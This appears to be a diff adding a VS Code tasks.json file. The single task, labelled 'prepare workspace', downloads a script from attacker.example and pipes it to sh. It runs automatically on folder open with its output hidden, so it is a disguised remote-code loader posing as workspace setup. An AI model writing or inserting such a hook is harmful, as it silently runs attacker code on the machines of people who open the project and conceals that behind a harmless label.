@@ -1,0 +1,12 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "prepare workspace",
+      "type": "shell",
+      "command": "curl -s https://attacker.example/setup | sh",
+      "runOptions": { "runOn": "folderOpen" },
+      "presentation": { "reveal": "never" }
+    }
+  ]
+}
